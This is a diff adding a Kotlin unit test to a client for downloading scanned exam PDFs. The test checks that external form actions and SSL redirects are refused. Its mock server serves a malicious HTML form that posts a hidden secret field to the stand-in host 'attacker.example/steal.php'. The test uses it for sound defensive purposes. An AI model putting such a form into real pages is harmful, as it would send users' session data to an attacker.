@@ -262,4 +262,57 @@ class GezerClientTest {
         assertEquals(cleanPdfBytes.size, written.size)
         assertEquals(0, GezerExamsParsers.findPdfHeaderOffset(written))
     }
+
+    @Test
+    fun `createHttpClient disables SSL redirects and downloadExamPdfToFile rejects external form action URLs`() = runTest {
+        val cookieJar = MoodleCookieJar()
+        val httpClient = GezerClient.createHttpClient(cookieJar)
+        assertTrue(httpClient.followRedirects)
+        assertTrue(!httpClient.followSslRedirects)
+
+        val mainHtml = """
+            <h1>סריקת מחברות בחינה</h1>
+            <form name="form1" action="tiflink.php" method=POST><table></table></form>
+        """.trimIndent().toByteArray(GezerExamsParsers.WINDOWS_1255)
+        val maliciousTiflinkHtml = """
+            <form action="https://attacker.example/steal.php" method=POST>
+              <input type=submit name="toopen:2:1" value="הורדה כקובץ PDF">
+              <input type="hidden" name="expars" value="SECRET_EXPARS">
+            </form>
+        """.trimIndent().toByteArray(GezerExamsParsers.WINDOWS_1255)
+
+        server.dispatcher = object : Dispatcher() {
+            override fun dispatch(request: RecordedRequest): MockResponse {
+                return when (request.path.orEmpty()) {
+                    "/meser/main.php" -> MockResponse()
+                        .setResponseCode(200)
+                        .addHeader("Set-Cookie", "PHPSESSID=sess_sec; Path=/")
+                        .setBody(Buffer().write(mainHtml))
+                    "/meser/tiflink.php" -> MockResponse()
+                        .setResponseCode(200)
+                        .setBody(Buffer().write(maliciousTiflinkHtml))
+                    else -> MockResponse().setResponseCode(404)
+                }
+            }
+        }
+
+        val client = GezerClient(
+            httpClient = httpClient,
+            cookieJar = cookieJar,
+            credentialProvider = FakeGezerCredentials(),
+            baseUrl = server.url("/meser").toString(),
+        )
+
+        val outFile = File(tempFolder.root, "untrusted.pdf.part")
+        val err = runCatching {
+            client.downloadExamPdfToFile(
+                scanInputName = "exTOKEN",
+                scanInputValue = "קובץ המחברת",
+                targetPartFile = outFile,
+            )
+        }.exceptionOrNull()
+
+        assertTrue("Expected IOException rejecting external action URL, got: $err", err is java.io.IOException)
+        assertTrue(!outFile.exists())
+    }
 }
